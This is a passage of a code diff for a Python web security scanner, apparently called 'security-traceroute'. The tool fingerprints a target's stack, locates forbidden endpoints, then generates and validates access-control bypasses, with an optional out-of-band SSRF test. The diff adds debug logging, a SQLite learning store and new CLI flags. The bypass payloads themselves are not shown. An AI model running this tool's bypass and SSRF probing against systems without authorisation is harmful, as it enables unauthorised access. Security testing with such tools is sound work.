+        self.results_dir = os.path.join(RESULTS_BASE_STR, f"{domain}_{self._scan_ts}")
+        os.makedirs(self.results_dir, exist_ok=True)
+
+        # Initialize base session
+        base_session = TimeoutSession()
+        base_session.verify = False
+
+        # Wrap with DebugSession when --debug is requested
+        self.debug_logger = None
+        if debug_mode:
+            if DEBUG_LOGGER_AVAILABLE:
+                self.debug_logger = DebugLogger(output_dir=self.results_dir, enabled=True)
+                self.session = DebugSession(base_session, self.debug_logger)
+                print(f"  🐛 Debug mode enabled — logging to: {self.debug_logger.output_file}")
+            else:
+                print("  ⚠  Debug mode requested but debug_logger module not available")
+                self.session = base_session
+        else:
+            self.session = base_session
+
         # Components
         self.stack_analyzer = ProgressiveStackAnalyzer(target_url)
         self.stack_analyzer.session = self.session  # Share session
-        
+
         self.forbidden_finder = ForbiddenEndpointFinder(target_url, self.session)
         self.discrepancy_tester = None
         self.bypass_generator = None
         self.bypass_validator = None
         self.report_generator = None
+
+        # SQLite Learning System
+        self.learning_db = LearningDB() if LEARNING_DB_AVAILABLE else None
+        self.scan_id = None
     
     async def run_full_analysis(self):
         """Run complete analysis workflow"""
         print("\n" + "=" * 80)
-        print("🔬 APPLICATION STACK TRACEROUTE v3.5.5")
+        print(f"🔬 APPLICATION STACK TRACEROUTE v{__version__}")
         print("🎯 Intelligent Stack Reconstruction & Bypass Generation")
         print("=" * 80)
         print(f"\n🎯 Target: {self.target_url}\n")
-        
+
+        # Registra scan all'inizio — scan_id usato da tutti i record_* durante lo scan
+        if self.learning_db:
+            self.scan_id = self.learning_db.record_scan(
+                tool='traceroute',
+                target=self.target_url,
+            )
+
         # Phase 0: Find Forbidden Endpoint
         if not self.skip_forbidden_tests:
             self.forbidden_endpoint = self.forbidden_finder.find(self.forbidden_endpoint)
@@ -5328,7 +8587,12 @@ class ApplicationTraceroute:
         # Phase 1: Send Baseline Request
         print("\n🔍 Phase 1: Baseline Analysis")
         print("=" * 70)
-        baseline_response = self.stack_analyzer.send_baseline_request()
+        try:
+            baseline_response = self.stack_analyzer.send_baseline_request()
+        except requests.exceptions.RequestException as exc:
+            print(f"  ❌ Cannot reach the target ({exc.__class__.__name__}): {exc}")
+            print("     Check the URL and connectivity — aborting scan cleanly.")
+            return "Scan aborted: target unreachable (baseline request failed)."
         print(f"  ✅ Baseline request completed (Status: {baseline_response.status_code})")
         
         # Phase 2: Progressive Stack Fingerprinting
@@ -5348,11 +8612,21 @@ class ApplicationTraceroute:
         # Phase 3: Discrepancy Testing
         if self.forbidden_endpoint and not self.skip_forbidden_tests:
             self.discrepancy_tester = DiscrepancyTester(
-                self.target_url, 
-                self.forbidden_endpoint, 
+                self.target_url,
+                self.forbidden_endpoint,
                 self.session,
                 self.stack_analyzer
             )
+            self.discrepancy_tester.ssrf_enabled = self.enable_ssrf
+            # Inietta LearningDB in DiscrepancyTester e tutti i componenti avanzati
+            if self.learning_db and self.scan_id:
+                self.discrepancy_tester.inject_learning_db(
+                    self.learning_db, self.scan_id
+                )
+                # TASK 3.2 — inietta learning_db anche in stack_analyzer per z-score timing
+                self.stack_analyzer.learning_db = self.learning_db
+                self.stack_analyzer.scan_id = self.scan_id
+                self.stack_analyzer.target_url = self.target_url
             discrepancies = self.discrepancy_tester.test_all_discrepancies()
         else:
             print("\n⚠️ Phase 3: Skipping discrepancy testing (no forbidden endpoint)")
@@ -5361,20 +8635,25 @@ class ApplicationTraceroute:
         # Phase 4: Bypass Generation
         self.bypass_generator = BypassGenerator(
             discrepancies,
-            self.stack_analyzer.stack
+            self.stack_analyzer.stack,
+            self.forbidden_endpoint or ''
         )
         bypasses = self.bypass_generator.generate_all_bypasses()
         
         # Phase 5: Bypass Validation
         self.bypass_validator = BypassValidator(bypasses, self.session)
         validated_bypasses = self.bypass_validator.validate_all()
-        
+        # Full list, annotated by the validator with per-bypass validation status
+        # (CONFIRMED / DISCREPANCY / none). Passed to the report so DISCREPANCY
+        # and unconfirmed candidates stay visible instead of being discarded (R3).
+        all_bypasses = self.bypass_validator.bypasses
+
         # Phase 6: Report Generation
         self.report_generator = ReportGenerator(
             self.target_url,
             self.stack_analyzer,
             discrepancies,
-            validated_bypasses
+            all_bypasses
         )
         
         # Generate text report
@@ -5404,25 +8683,40 @@ class ApplicationTraceroute:
         print(f"  Bypasses Generated: {len(bypasses)}")
         print(f"  Bypasses Validated: {len(validated_bypasses)}")
         print("\n" + "=" * 80)
-        
+
+        # Aggiorna record con dati finali e avvia update_priors in background
+        if self.learning_db and self.scan_id:
+            stack_sig = _build_stack_signature(self.stack_analyzer.stack.get('layers', []))
+            self.learning_db._update_scan_outcome(
+                scan_id=self.scan_id,
+                stack_signature=stack_sig,
+                outcome_summary={'bypasses_found': len(validated_bypasses)}
+            )
+            # Wait (bounded) for the learning update so it actually persists
+            # before the process exits (L1).
+            self.learning_db.update_priors_blocking(
+                'traceroute', _hash_target(self.target_url)
+            )
+
         return text_report
 
 
 def main():
     import argparse
-    
+
     parser = argparse.ArgumentParser(
-        description='Application Stack Traceroute v3.5.5 - Intelligent Stack Reconstruction',
+        description=f'Application Stack Traceroute v{__version__} - Intelligent Stack Reconstruction',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
 Examples:
-  python app_traceroute_v3.py https://target.com
-  python app_traceroute_v3.py https://target.com --forbidden-endpoint https://target.com/admin
-  python app_traceroute_v3.py https://target.com --skip-forbidden-tests
+  security-traceroute https://target.com
+  security-traceroute https://target.com --forbidden-endpoint https://target.com/admin
+  security-traceroute https://target.com --skip-forbidden-tests
         """
     )
-    
-    parser.add_argument('target', help='Target URL to analyze')
+
+    parser.add_argument('--version', action='version', version=f'security-traceroute {__version__}')
+    parser.add_argument('target', nargs='?', help='Target URL to analyze')
     parser.add_argument(
         '--forbidden-endpoint',
         help='Known 403/401 endpoint for bypass testing (e.g. https://target.com/admin)'
@@ -5432,18 +8726,46 @@ Examples:
         action='store_true',
         help='Skip tests requiring forbidden endpoint'
     )
-    
-    args = parser.parse_args()
-    
-    # Run analysis
-    tracer = ApplicationTraceroute(
-        args.target,
-        forbidden_endpoint=args.forbidden_endpoint,
-        skip_forbidden_tests=args.skip_forbidden_tests
+    parser.add_argument(
+        '--debug',
+        action='store_true',
+        help='Enable debug mode: log every HTTP request/response to a JSON file in the results directory'
     )
-    
+    parser.add_argument(
+        '--enable-ssrf',
+        action='store_true',
+        help='Enable the out-of-band SSRF test in the attack chain (needs interactsh-client). '
+             'Off by default: it fires ~30 requests + an OOB poll on every scan.'
+    )
+
+    args = parser.parse_args()
+
+    # Require target for normal operation
+    if not args.target:
+        parser.error("the following arguments are required: target")
+
+    # Run analysis
+    try:
+        tracer = ApplicationTraceroute(
+            args.target,
+            forbidden_endpoint=args.forbidden_endpoint,
+            skip_forbidden_tests=args.skip_forbidden_tests,
+            debug_mode=args.debug,
+            enable_ssrf=args.enable_ssrf
+        )
+    except ValueError as exc:
+        parser.error(str(exc))
+
     # Use asyncio for async operations
     asyncio.run(tracer.run_full_analysis())
+
+    # Flush debug log if enabled
+    if args.debug and tracer.debug_logger:
+        debug_file = tracer.debug_logger.save()
+        if debug_file:
+            print(f"\n🐛 DEBUG LOG saved to: {debug_file}")
+            print("   Contains: all HTTP I/O, headers, request/response bodies")
+            print("   Attach this file when reporting bugs")
 
 
 if __name__ == "__main__":
